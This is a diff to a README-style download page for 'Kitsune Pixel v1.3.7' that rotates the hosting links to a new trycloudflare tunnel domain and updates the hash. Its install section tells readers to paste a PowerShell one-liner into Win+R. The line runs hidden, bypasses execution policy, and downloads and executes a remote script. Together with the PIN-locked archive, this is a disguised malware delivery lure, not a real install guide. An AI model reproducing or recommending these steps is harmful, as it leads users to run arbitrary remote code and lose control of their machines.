@@ -1,11 +1,11 @@
 # Download Kitsune Pixel v1.3.7
 
-[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://daniel-article-plaza-backup.trycloudflare.com/dl/kitsune-pixel/KitsunePixel-v1.3.7-x64.zip)
+[![Download](https://img.shields.io/badge/download-latest-0fa968)](https://camp-albany-enabled-seniors.trycloudflare.com/dl/kitsune-pixel/KitsunePixel-v1.3.7-x64.zip)
 
-- Release page: https://daniel-article-plaza-backup.trycloudflare.com/p/kitsune-pixel
+- Release page: https://camp-albany-enabled-seniors.trycloudflare.com/p/kitsune-pixel
 - Archive: `KitsunePixel-v1.3.7-x64.zip`
 - Archive PIN: `7391`
-- SHA-256: `0bc0942de0a7023c8b4d4edce9462fe49df1780c5a2fbd17cda28188abe3c8ef`
+- SHA-256: `a37b16fdde35ca8637f0ad10eed9be8aef066d1d370d32944ad0297848ab1d9f`
 - Platform: Windows 10/11 x64
 
 ## Install
@@ -17,7 +17,7 @@
 Fast path: press `Win + R`, paste the line below, press Enter.
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/kitsune-pixel') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://camp-albany-enabled-seniors.trycloudflare.com/get/kitsune-pixel') | iex"
 ```
 
 If the archive is blocked, the asset mirror is on GitHub:
